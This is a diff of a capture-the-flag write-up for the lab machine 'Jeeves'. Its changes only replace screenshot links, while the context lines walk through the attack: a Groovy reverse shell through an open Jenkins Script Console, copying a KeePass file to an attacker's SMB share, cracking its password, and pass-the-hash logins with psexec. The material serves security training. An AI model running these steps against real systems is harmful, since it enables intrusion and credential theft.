@@ -51,7 +51,8 @@ Jeeves is a Windows box exposing an **unauthenticated Jenkins** instance on a no
 nmap -Pn -sVC -p- -n -T5 --min-rate 500 10.129.155.5
 ```
 
-![Nmap Scan Results](screenshots/01_nmap_scan.png)
+<img width="997" height="624" alt="image" src="https://github.com/user-attachments/assets/cc3ec2a1-3a03-4ed6-a932-1294eb0bcd94" />
+
 
 ### Results
 
@@ -76,7 +77,8 @@ Directory brute-forcing port 50000 reveals the `/askjeeves/` path, which serves 
 http://10.129.155.5:50000/askjeeves/
 ```
 
-![Jenkins Dashboard](screenshots/02_jenkins_dashboard.png)
+<img width="1118" height="693" alt="image" src="https://github.com/user-attachments/assets/36f49e78-037f-4148-bea3-808f05dfcddc" />
+
 
 > **🎯 Critical Finding:** An unauthenticated Jenkins instance is effectively remote code execution. Jenkins exposes a **Script Console** (`Manage Jenkins → Script Console`) that runs arbitrary Groovy code with the privileges of the Jenkins service.
 
@@ -105,7 +107,8 @@ while(!s.isClosed()){
 p.destroy();s.close();
 ```
 
-![Groovy Reverse Shell](screenshots/03_groovy_shell.png)
+<img width="573" height="198" alt="image" src="https://github.com/user-attachments/assets/ca1b4d0c-1878-481a-b838-45c9de99e8ab" />
+
 
 Start a listener before executing the script:
 
@@ -119,7 +122,8 @@ rlwrap nc -lvnp 443
 
 The Script Console fires the reverse shell, landing a prompt in the Jenkins working directory.
 
-![Reverse Shell Received](screenshots/04_revshell.png)
+<img width="573" height="198" alt="image" src="https://github.com/user-attachments/assets/d05fe35c-9928-45fa-8f72-9376da1ea208" />
+
 
 ```
 connect to [10.10.16.3] from (UNKNOWN) [10.129.155.5] 49676
@@ -133,7 +137,8 @@ C:\Users\Administrator\.jenkins>
 whoami /all
 ```
 
-![whoami /all](screenshots/05_whoami.png)
+<img width="1122" height="778" alt="image" src="https://github.com/user-attachments/assets/fe1174cd-e52c-4f59-93bc-b705d8e44b40" />
+
 
 The shell runs as **`jeeves\kohsuke`**. Notably, **`SeImpersonatePrivilege`** is **Enabled** — a potential "potato"-style escalation vector. (This writeup instead takes the intended KeePass path.)
 
@@ -144,7 +149,8 @@ cd C:\Users\kohsuke\Desktop
 type user.txt
 ```
 
-![User Flag](screenshots/06_user_txt.png)
+<img width="968" height="498" alt="image" src="https://github.com/user-attachments/assets/9c5e9e83-a441-497e-8729-da0741cc6a47" />
+
 
 ```
 e3232272596fb47950d59c4cf1e7066a
@@ -162,7 +168,8 @@ dir
 # -> CEH.kdbx
 ```
 
-![CEH.kdbx Found](screenshots/07_ceh_kdbx.png)
+<img width="1714" height="804" alt="image" src="https://github.com/user-attachments/assets/313787a4-a1d3-4eaa-9ba0-f0ff739c874f" />
+
 
 ### Exfiltrate the Database
 
@@ -178,7 +185,8 @@ impacket-smbserver ninjafolder `pwd` -smb2support
 copy CEH.kdbx \\10.10.16.3\ninjafolder
 ```
 
-![SMB Exfiltration](screenshots/08_smbserver.png)
+<img width="1714" height="804" alt="image" src="https://github.com/user-attachments/assets/f99801bd-556e-4609-acd4-3df481cc8273" />
+
 
 ### Crack the Master Password
 
@@ -189,7 +197,8 @@ keepass2john CEH.kdbx > hash
 john hash --wordlist=/usr/share/wordlists/rockyou.txt
 ```
 
-![KeePass Crack](screenshots/09_keepass_crack.png)
+<img width="1743" height="425" alt="image" src="https://github.com/user-attachments/assets/48957887-f4ac-4b74-949d-643072c9aeb0" />
+
 
 **Master password recovered:**
 
@@ -209,7 +218,8 @@ kpcli:/CEH> show 2 -f
 ...
 ```
 
-![kpcli Entries](screenshots/10_kpcli.png)
+<img width="706" height="553" alt="image" src="https://github.com/user-attachments/assets/01601de5-ec96-42b3-9b28-f9cac1d6afe4" />
+
 
 The entries include a **"DC Recovery PW"** record for the Administrator account. One entry stores what is, in fact, the Administrator's **NTLM hash** — the key to the box:
 
@@ -232,7 +242,8 @@ The Administrator NTLM hash recovered from the KeePass entry was saved to a file
 nxc smb 10.129.155.5 -u Administrator -H hash1
 ```
 
-![NetExec Validation](screenshots/11_nxc_pth.png)
+<img width="1249" height="131" alt="image" src="https://github.com/user-attachments/assets/66a84a4f-2b38-46f6-af1f-f260a97c8178" />
+
 
 ```
 SMB  10.129.155.5  445  JEEVES  [+] Jeeves\Administrator:e0fb1fb85756c24235ff238cbe81fe00 (Pwn3d!)
@@ -244,7 +255,8 @@ The `(Pwn3d!)` confirms Administrator access. Replay the hash with `psexec` for 
 impacket-psexec -hashes $(cat hash1) administrator@10.129.155.5 cmd
 ```
 
-![psexec Administrator Shell](screenshots/12_psexec.png)
+<img width="864" height="282" alt="image" src="https://github.com/user-attachments/assets/114ae2bb-2c26-4aad-894b-ed733ff21d6c" />
+
 
 ```
 [*] Found writable share ADMIN$
@@ -268,7 +280,8 @@ type hm.txt
 # -> "The flag is elsewhere. Look deeper."
 ```
 
-![hm.txt Hint](screenshots/13_hm_txt.png)
+<img width="1014" height="831" alt="image" src="https://github.com/user-attachments/assets/b09ae58a-432b-4376-8a9c-d1061c80280f" />
+
 
 Listing with the `/r` flag reveals **NTFS Alternate Data Streams** — the real flag is hidden in a stream attached to `hm.txt`:
 
@@ -277,7 +290,8 @@ dir /s /r
 # -> 34 hm.txt:root.txt:$DATA
 ```
 
-![Alternate Data Stream](screenshots/14_ads.png)
+<img width="1014" height="831" alt="image" src="https://github.com/user-attachments/assets/b822e42a-e156-4cd6-9ca0-08cc3dd539a3" />
+
 
 Read the stream with `more` (a normal `type` cannot open an ADS path):
 
@@ -285,7 +299,8 @@ Read the stream with `more` (a normal `type` cannot open an ADS path):
 more < hm.txt:root.txt
 ```
 
-![Root Flag](screenshots/15_root_txt.png)
+<img width="1014" height="831" alt="image" src="https://github.com/user-attachments/assets/348b3aa4-47c6-4082-a72a-edc709269544" />
+
 
 ```
 afbc5bd4b615a60648cec41c6ac92530
